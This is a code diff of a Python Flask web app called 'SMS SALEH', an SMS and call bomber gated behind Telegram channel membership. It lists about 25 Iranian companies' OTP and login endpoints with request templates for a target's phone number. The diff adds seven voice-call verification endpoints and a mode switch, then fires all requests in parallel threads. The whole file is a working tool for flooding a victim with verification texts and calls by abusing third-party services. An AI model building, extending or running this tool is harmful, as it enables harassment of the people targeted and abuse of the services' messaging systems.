@@ -1,6 +1,6 @@
 """
-SMS SALEH - Cyber SMS Sender
-System: Deep Link Telegram Auth + Webhook Bot + Polling
+SMS SALEH - Cyber SMS & Call Sender
+System: Deep Link Telegram Auth + Webhook Bot + Polling + SMS/CALL modes
 """
 
 import os
@@ -46,95 +46,151 @@ SEND_ENABLED = True
 
 
 # ================== ذخیره‌ی موقت توکن‌ها ==================
-# token -> {"chat_id": int, "verified": bool, "created": float}
 VERIFY_TOKENS = {}
-# chat_id -> verified
 VERIFIED_USERS = {}
-# token -> chat_id (وقتی کاربر /start رو می‌زنه)
 TOKEN_TO_CHAT = {}
 
-TOKEN_TTL = 600  # ۱۰ دقیقه اعتبار توکن
+TOKEN_TTL = 600  # ۱۰ دقیقه
 # ==========================================================
 
 
-# ================== ۲۵ سرویس ==================
+# ================== سرویس‌ها ==================
 DEFAULT_SERVICES = [
-    {"name": "Tapsi", "method": "POST", "url": "https://tap33.me/api/v2/user",
+    # ── SMS services ──
+    {"name": "Tapsi", "method": "POST", "tags": ["sms", "ride"],
+     "url": "https://tap33.me/api/v2/user",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"credential": {"phoneNumber": "{local}", "role": "PASSENGER"}}},
-    {"name": "Snapp", "method": "POST", "url": "https://app.snapp.taxi/api/api-passenger-oauth/v3/mutotp",
+    {"name": "Snapp", "method": "POST", "tags": ["sms", "ride"],
+     "url": "https://app.snapp.taxi/api/api-passenger-oauth/v3/mutotp",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"cellphone": "{cc}"}},
-    {"name": "Torob", "method": "GET", "url": "https://api.torob.com/a/phone/send-pin/",
+    {"name": "Torob", "method": "GET", "tags": ["sms", "market"],
+     "url": "https://api.torob.com/a/phone/send-pin/",
      "headers": {"User-Agent": "{ua}"}, "params": {"phone_number": "{local}"}},
-    {"name": "Divar", "method": "POST", "url": "https://api.divar.ir/v5/auth/authenticate",
+    {"name": "Divar", "method": "POST", "tags": ["sms", "market"],
+     "url": "https://api.divar.ir/v5/auth/authenticate",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"phone": "{intl}"}},
-    {"name": "Digikala Jet", "method": "POST", "url": "https://api.digikalajet.ir/user/login-register/",
+    {"name": "Digikala Jet", "method": "POST", "tags": ["sms", "market"],
+     "url": "https://api.digikalajet.ir/user/login-register/",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"phone": "{local}"}},
-    {"name": "Sheypoor", "method": "POST", "url": "https://www.sheypoor.com/auth",
+    {"name": "Sheypoor", "method": "POST", "tags": ["sms", "market"],
+     "url": "https://www.sheypoor.com/auth",
      "headers": {"Content-Type": "application/x-www-form-urlencoded", "User-Agent": "{ua}"},
      "data": {"username": "{local}"}},
-    {"name": "BaSalam", "method": "POST", "url": "https://api.basalam.com/user",
+    {"name": "BaSalam", "method": "POST", "tags": ["sms", "market"],
+     "url": "https://api.basalam.com/user",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"variables": {"mobile": "{local}"},
                  "query": "mutation verificationCodeRequest($mobile: MobileScalar!) { mobileVerificationCodeRequest(mobile: $mobile) { success } }"}},
-    {"name": "SnappFood", "method": "POST", "url": "https://snappfood.ir/mobile/v2/user/loginMobileWithNoPass",
+    {"name": "SnappFood", "method": "POST", "tags": ["sms", "food"],
+     "url": "https://snappfood.ir/mobile/v2/user/loginMobileWithNoPass",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"cellphone": "{local}", "client": "PWA"}},
-    {"name": "ShahrFarsh", "method": "POST", "url": "https://shahrfarsh.com/Account/Login",
+    {"name": "ShahrFarsh", "method": "POST", "tags": ["sms", "market"],
+     "url": "https://shahrfarsh.com/Account/Login",
      "headers": {"Content-Type": "application/x-www-form-urlencoded", "User-Agent": "{ua}"},
      "data": {"phoneNumber": "{local}"}},
-    {"name": "Alopeyk Safir", "method": "POST", "url": "https://api.alopeyk.com/safir-service/api/v1/login",
+    {"name": "Alopeyk Safir", "method": "POST", "tags": ["sms", "delivery"],
+     "url": "https://api.alopeyk.com/safir-service/api/v1/login",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"phone": "{local}"}},
-    {"name": "GapFilm", "method": "POST", "url": "https://core.gapfilm.ir/api/v3.1/Account/Login",
+    {"name": "GapFilm", "method": "POST", "tags": ["sms", "media"],
+     "url": "https://core.gapfilm.ir/api/v3.1/Account/Login",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"Type": 3, "Username": "{intl}", "SourceChannel": "GF_WebSite"}},
-    {"name": "Otaghak", "method": "POST", "url": "https://core.otaghak.com/odata/Otaghak/Users/SendVerificationCode",
+    {"name": "Otaghak", "method": "POST", "tags": ["sms", "travel"],
+     "url": "https://core.otaghak.com/odata/Otaghak/Users/SendVerificationCode",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"userName": "{local}"}},
-    {"name": "Achareh", "method": "POST", "url": "https://api.achareh.co/v2/accounts/login/",
+    {"name": "Achareh", "method": "POST", "tags": ["sms", "services"],
+     "url": "https://api.achareh.co/v2/accounts/login/",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"phone": "98{cc}"}},
-    {"name": "Lendo", "method": "POST", "url": "https://api.lendo.ir/api/customer/auth/send-otp",
+    {"name": "Lendo", "method": "POST", "tags": ["sms", "fintech"],
+     "url": "https://api.lendo.ir/api/customer/auth/send-otp",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"mobile": "{local}"}},
-    {"name": "Dastaneman", "method": "POST", "url": "https://dastaneman.com/User/SendCode",
+    {"name": "Dastaneman", "method": "POST", "tags": ["sms", "books"],
+     "url": "https://dastaneman.com/User/SendCode",
      "headers": {"Content-Type": "application/x-www-form-urlencoded", "User-Agent": "{ua}"},
      "data": {"mobile": "0098{cc}"}},
-    {"name": "Account724", "method": "POST", "url": "https://account724.com/wp-admin/admin-ajax.php",
+    {"name": "Account724", "method": "POST", "tags": ["sms", "market"],
+     "url": "https://account724.com/wp-admin/admin-ajax.php",
      "headers": {"Content-Type": "application/x-www-form-urlencoded", "User-Agent": "{ua}"},
      "data": {"action": "stm_login_register", "type": "mobile", "input": "{local}"}},
-    {"name": "Jabama", "method": "POST", "url": "https://taraazws.jabama.com/api/v4/account/send-code",
+    {"name": "Jabama", "method": "POST", "tags": ["sms", "travel"],
+     "url": "https://taraazws.jabama.com/api/v4/account/send-code",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"mobile": "{local}"}},
-    {"name": "Zarinplus", "method": "POST", "url": "https://api.zarinplus.com/user/zarinpal-login",
+    {"name": "Zarinplus", "method": "POST", "tags": ["sms", "fintech"],
+     "url": "https://api.zarinplus.com/user/zarinpal-login",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"phone_number": "98{cc}"}},
-    {"name": "Pinket", "method": "POST", "url": "https://pinket.com/api/cu/v2/phone-verification",
+    {"name": "Pinket", "method": "POST", "tags": ["sms", "market"],
+     "url": "https://pinket.com/api/cu/v2/phone-verification",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"phoneNumber": "{local}"}},
-    {"name": "Balad", "method": "POST", "url": "https://account.api.balad.ir/api/web/auth/login/",
+    {"name": "Balad", "method": "POST", "tags": ["sms", "ride"],
+     "url": "https://account.api.balad.ir/api/web/auth/login/",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"phone_number": "{local}", "os_type": "W"}},
-    {"name": "Sibche", "method": "POST", "url": "https://api.sibche.com/profile/sendCode",
+    {"name": "Sibche", "method": "POST", "tags": ["sms", "market"],
+     "url": "https://api.sibche.com/profile/sendCode",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"mobile": "{local}"}},
-    {"name": "Tapsi Drivers", "method": "POST", "url": "https://api.tapsi.ir/api/v2.2/user",
+    {"name": "Tapsi Drivers", "method": "POST", "tags": ["sms", "ride"],
+     "url": "https://api.tapsi.ir/api/v2.2/user",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"credential": {"phoneNumber": "{local}", "role": "DRIVER"}, "otpOption": "SMS"}},
-    {"name": "Snapp Market", "method": "POST", "url": "https://api.snapp.market/mart/v1/user/loginMobileWithNoPass",
+    {"name": "Snapp Market", "method": "POST", "tags": ["sms", "market"],
+     "url": "https://api.snapp.market/mart/v1/user/loginMobileWithNoPass",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "params": {"cellphone": "{local}"}},
-    {"name": "Rubika", "method": "POST", "url": "https://messengerg2c4.iranlms.ir/",
+    {"name": "Rubika", "method": "POST", "tags": ["sms", "chat"],
+     "url": "https://messengerg2c4.iranlms.ir/",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"api_version": "3", "method": "sendCode",
                  "data": {"phone_number": "{intl}", "send_type": "SMS"}}},
-    {"name": "Bale", "method": "POST", "url": "https://api.bale.ai/v1/users/login",
+    {"name": "Bale", "method": "POST", "tags": ["sms", "chat"],
+     "url": "https://api.bale.ai/v1/users/login",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"phone_number": "{intl}", "send_type": "SMS"}},
+
+    # ── CALL services ──
+    {"name": "Trip (Call)", "method": "POST", "tags": ["call", "travel"],
+     "url": "https://gateway.trip.ir/api/Totp",
+     "headers": {"Content-Type": "application/json", "Accept": "application/json",
+                 "Origin": "https://trip.ir", "User-Agent": "{ua}"},
+     "payload": {"PhoneNumber": "{local}"}},
+    {"name": "Paklean (Call)", "method": "POST", "tags": ["call", "services"],
+     "url": "https://client.api.paklean.com/user/resendVoiceCode",
+     "headers": {"Content-Type": "application/json", "Accept": "application/json",
+                 "Origin": "https://paklean.com", "User-Agent": "{ua}"},
+     "payload": {"username": "{local}"}},
+    {"name": "Ragham (Call)", "method": "POST", "tags": ["call", "fintech"],
+     "url": "https://web.raghamapp.com/api/users/code",
+     "headers": {"Content-Type": "application/json", "Accept": "application/json",
+                 "Origin": "https://raghamapp.com", "User-Agent": "{ua}"},
+     "payload": {"phone": "{intl}"}},
+    {"name": "MrBilit (Call)", "method": "GET", "tags": ["call", "travel"],
+     "url": "https://auth.mrbilit.com/api/Token/send/byCall?mobile={local}",
+     "headers": {"Accept": "application/json", "Origin": "https://mrbilit.com",
+                 "User-Agent": "{ua}"}},
+    {"name": "Gap (Call)", "method": "GET", "tags": ["call", "chat"],
+     "url": "https://core.gap.im/v1/user/resendCode.json?mobile={intl}&type=IVR",
+     "headers": {"Accept": "application/json", "User-Agent": "{ua}"}},
+    {"name": "Azki (Call)", "method": "GET", "tags": ["call", "insurance"],
+     "url": "https://www.azki.com/api/vehicleorder/api/customer/register/login-with-vocal-verification-code?phoneNumber={local}",
+     "headers": {"Accept": "application/json", "Origin": "https://www.azki.com",
+                 "User-Agent": "{ua}"}},
+    {"name": "Novibook (Call)", "method": "POST", "tags": ["call", "books"],
+     "url": "https://novinbook.com/index.php?route=account/phone",
+     "headers": {"Content-Type": "application/x-www-form-urlencoded",
+                 "Origin": "https://novinbook.com", "User-Agent": "{ua}"},
+     "data": "phone={local}&call=yes"},
 ]
 
 
@@ -156,7 +212,6 @@ SERVICES = load_services()
 
 # ================== تلگرام ==================
 def tg_api(method, **kwargs):
-    """فراخوانی Telegram Bot API"""
     try:
         url = f"https://api.telegram.org/bot{BOT_TOKEN}/{method}"
         r = requests.post(url, json=kwargs, timeout=10)
@@ -167,7 +222,6 @@ def tg_api(method, **kwargs):
 
 
 def send_telegram_message(chat_id, text, reply_markup=None):
-    """ارسال پیام به کاربر"""
     kwargs = {"chat_id": chat_id, "text": text, "parse_mode": "HTML"}
     if reply_markup:
         kwargs["reply_markup"] = reply_markup
@@ -175,7 +229,6 @@ def send_telegram_message(chat_id, text, reply_markup=None):
 
 
 def check_channel_member(chat_id: int) -> bool:
-    """چک می‌کنه که آیا این chat_id عضو کانال هست یا نه"""
     try:
         url = f"https://api.telegram.org/bot{BOT_TOKEN}/getChatMember"
         r = requests.get(url, params={
@@ -194,29 +247,22 @@ def check_channel_member(chat_id: int) -> bool:
 # ================== Webhook ربات ==================
 @app.route("/telegram-webhook", methods=["POST"])
 def telegram_webhook():
-    """دریافت پیام‌ها و callbackها از تلگرام"""
     data = request.get_json(silent=True) or {}
 
-    # ─── پیام جدید ───
     if "message" in data:
         msg = data["message"]
         chat_id = msg["chat"]["id"]
         text = msg.get("text", "")
 
-        # /start با توکن
         if text.startswith("/start"):
             parts = text.split(maxsplit=1)
             token = parts[1].strip() if len(parts) > 1 else ""
 
             if token:
-                # ذخیره chat_id با توکن
                 TOKEN_TO_CHAT[token] = chat_id
-
-                # چک عضویت
                 is_member = check_channel_member(chat_id)
 
                 if is_member:
-                    # کاربر قبلاً عضو هست
                     VERIFY_TOKENS[token] = {
                         "chat_id": chat_id,
                         "verified": True,
@@ -230,12 +276,13 @@ def telegram_webhook():
                         "حالا به سایت برگردید و روی دکمه «عضو شدم، بررسی کن» بزنید."
                     )
                 else:
-                    # نیاز به عضویت
                     keyboard = {
                         "inline_keyboard": [[
-                            {"text": "📢 عضویت در کانال", "url": f"https://t.me/{CHANNEL_USERNAME.lstrip('@')}"}
+                            {"text": "📢 عضویت در کانال",
+                             "url": f"https://t.me/{CHANNEL_USERNAME.lstrip('@')}"}
                         ], [
-                            {"text": "✅ عضو شدم، بررسی کن", "callback_data": f"verify:{token}"}
+                            {"text": "✅ عضو شدم، بررسی کن",
+                             "callback_data": f"verify:{token}"}
                         ]]
                     }
                     send_telegram_message(
@@ -246,16 +293,13 @@ def telegram_webhook():
                         reply_markup=keyboard
                     )
 
-    # ─── Callback Query (دکمه‌ها) ───
     if "callback_query" in data:
         cb = data["callback_query"]
         chat_id = cb["from"]["id"]
         cb_data = cb.get("data", "")
 
-        # دکمه «عضو شدم، بررسی کن»
         if cb_data.startswith("verify:"):
             token = cb_data.replace("verify:", "")
-
             is_member = check_channel_member(chat_id)
 
             if is_member:
@@ -266,7 +310,6 @@ def telegram_webhook():
                 }
                 VERIFIED_USERS[chat_id] = True
 
-                # پاسخ به callback
                 tg_api("answerCallbackQuery",
                        callback_query_id=cb["id"],
                        text="✅ تأیید شد! حالا به سایت برگردید.")
@@ -428,6 +471,15 @@ HTML_APP = r"""
           padding: 20px; margin-bottom: 16px; box-shadow: 0 0 15px rgba(0,255,65,.1); }
   .label { font-size: 11px; color: var(--muted); margin-bottom: 8px; display: block;
            font-weight: 500; letter-spacing: 2px; font-family: monospace; text-transform: uppercase; }
+  .mode-tabs { display: flex; gap: 8px; }
+  .mode-tab { flex: 1; padding: 12px 6px; background: var(--card2);
+              border: 1px solid var(--border); border-radius: 10px;
+              color: var(--muted); font-size: 12px; font-weight: 700;
+              cursor: pointer; transition: all .2s;
+              font-family: monospace; letter-spacing: 1px; }
+  .mode-tab.active { background: linear-gradient(135deg, var(--green2), var(--green3));
+                     color: #000; border-color: var(--green);
+                     box-shadow: 0 0 15px rgba(0,255,65,.5); }
   input[type="tel"] { width: 100%; padding: 16px 18px; background: var(--card2);
                       border: 1px solid var(--border); border-radius: 12px; color: var(--green);
                       font-size: 18px; outline: none;
@@ -477,7 +529,7 @@ HTML_APP = r"""
     <img src="/logo.png" alt="SMS SALEH" class="logo" onerror="this.style.display='none'">
   </div>
   <h1 class="title">SMS SALEH</h1>
-  <p class="subtitle">CYBER SMS SENDER</p>
+  <p class="subtitle">CYBER SMS &amp; CALL</p>
 
   <div class="total-counter">
     <div class="total-label">Total Messages Sent</div>
@@ -492,7 +544,13 @@ HTML_APP = r"""
   </div>
 
   <div class="card">
-    <span class="label">Phone Number</span>
+    <span class="label">حالت ارسال</span>
+    <div class="mode-tabs">
+      <button class="mode-tab active" data-mode="both" onclick="setMode('both')">SMS + CALL</button>
+      <button class="mode-tab" data-mode="sms" onclick="setMode('sms')">SMS</button>
+      <button class="mode-tab" data-mode="call" onclick="setMode('call')">CALL</button>
+    </div>
+    <span class="label" style="margin-top:14px">Phone Number</span>
     <input type="tel" id="phone" placeholder="09051234567 یا 9051234567"
            maxlength="15" autocomplete="off" inputmode="tel">
     <button class="btn" id="sendBtn" onclick="send()">ارسال</button>
@@ -538,7 +596,15 @@ initMatrix();
 setInterval(drawMatrix, 33);
 window.addEventListener("resize", initMatrix);
 
+let currentMode = "both";
 let totalSent = 0, totalErrors = 0, totalSuccess = 0, rounds = 0;
+
+function setMode(mode) {
+  currentMode = mode;
+  document.querySelectorAll(".mode-tab").forEach(b => {
+    b.classList.toggle("active", b.dataset.mode === mode);
+  });
+}
 
 function setLoading(loading) {
   const btn = $("sendBtn");
@@ -565,7 +631,7 @@ async function send() {
     const res = await fetch("/send", {
       method: "POST",
       headers: {"Content-Type": "application/json"},
-      body: JSON.stringify({phone: raw})
+      body: JSON.stringify({phone: raw, mode: currentMode})
     });
     const data = await res.json();
     if (data.error) {
@@ -668,7 +734,7 @@ HTML_LOGIN = r"""
 <div class="box">
   <img src="/logo.png" alt="SMS SALEH" class="logo" onerror="this.style.display='none'">
   <h1>SMS SALEH</h1>
-  <p class="subtitle">CYBER SMS SENDER</p>
+  <p class="subtitle">CYBER SMS &amp; CALL</p>
 
   <div class="msg">
     🔒 <b>دسترسی محدود</b><br>
@@ -699,16 +765,12 @@ async function startLogin() {
       return;
     }
 
-    // ذخیره‌ی توکن برای polling
     localStorage.setItem("verify_token", data.token);
     sessionStorage.setItem("verify_token", data.token);
 
     showStatus("در حال انتقال به تلگرام...", "waiting");
-
-    // انتقال به ربات تلگرام
     window.location.href = "https://t.me/" + data.bot_username + "?start=" + data.token;
 
-    // شروع polling
     setTimeout(() => startPolling(data.token), 2000);
   } catch (e) {
     showStatus("خطا در ارتباط با سرور", "error");
@@ -728,9 +790,7 @@ function startPolling(token) {
       } else {
         showStatus("⏳ منتظر تأیید عضویت...", "waiting");
       }
-    } catch (e) {
-      // خطا رو نادیده بگیر
-    }
+    } catch (e) {}
   }, 3000);
 }
 
@@ -741,7 +801,6 @@ function showStatus(text, type) {
   el.textContent = text;
 }
 
-// اگه توکن قبلی هست، polling رو ادامه بده
 const existingToken = localStorage.getItem("verify_token");
 if (existingToken) {
   startPolling(existingToken);
@@ -760,7 +819,6 @@ def login():
 
 @app.route("/start-login", methods=["POST"])
 def start_login():
-    """ساخت توکن یکتا و برگرداندن لینک ربات"""
     token = secrets.token_urlsafe(16)
     VERIFY_TOKENS[token] = {
         "chat_id": None,
@@ -776,18 +834,15 @@ def start_login():
 
 @app.route("/check-status/<token>")
 def check_status(token):
-    """چک وضعیت تأیید - توسط صفحه لاگین polling می‌شه"""
     info = VERIFY_TOKENS.get(token)
     if not info:
         return jsonify({"verified": False})
 
-    # چک انقضا
     if time.time() - info["created"] > TOKEN_TTL:
         VERIFY_TOKENS.pop(token, None)
         return jsonify({"verified": False})
 
     if info["verified"] and info["chat_id"]:
-        # session بساز
         session["chat_id"] = info["chat_id"]
         VERIFY_TOKENS.pop(token, None)
         return jsonify({"verified": True})
@@ -830,7 +885,6 @@ def send():
     if "chat_id" not in session:
         return jsonify({"error": "ابتدا وارد شوید"}), 401
 
-    # چک لحظه‌ای عضویت
     chat_id = session["chat_id"]
     if not check_channel_member(chat_id):
         session.clear()
@@ -841,9 +895,21 @@ def send():
 
     data = request.get_json(silent=True) or {}
     phone = data.get("phone", "")
+    mode = data.get("mode", "both")  # both | sms | call
+
     ctx = normalize_phone(phone)
     if not ctx:
         return jsonify({"error": "شماره نامعتبر است"}), 400
+
+    if mode == "sms":
+        targets = [s for s in SERVICES if "sms" in s.get("tags", [])]
+    elif mode == "call":
+        targets = [s for s in SERVICES if "call" in s.get("tags", [])]
+    else:
+        targets = SERVICES
+
+    if not targets:
+        return jsonify({"error": "سرویسی برای این حالت پیدا نشد"}), 400
 
     results = []
     threads = []
@@ -851,7 +917,7 @@ def send():
     def worker(svc):
         results.append(send_one(svc, ctx))
 
-    for svc in SERVICES:
+    for svc in targets:
         t = Thread(target=worker, args=(svc,), daemon=True)
         t.start()
         threads.append(t)
@@ -860,16 +926,14 @@ def send():
         t.join(timeout=12)
 
     results.sort(key=lambda x: (not x["ok"], x["name"]))
-    return jsonify({"results": results})
+    return jsonify({"results": results, "mode": mode})
 
 
 # ================== راه‌اندازی Webhook ==================
 @app.route("/setup-webhook")
 def setup_webhook():
-    """راه‌اندازی webhook ربات (یک بار باید صدا زده بشه)"""
     host = request.host
     webhook_url = f"https://{host}/telegram-webhook"
-
     try:
         r = requests.get(
             f"https://api.telegram.org/bot{BOT_TOKEN}/setWebhook",
@@ -887,7 +951,6 @@ def setup_webhook():
 
 @app.route("/webhook-info")
 def webhook_info():
-    """اطلاعات webhook فعلی"""
     try:
         r = requests.get(
             f"https://api.telegram.org/bot{BOT_TOKEN}/getWebhookInfo",
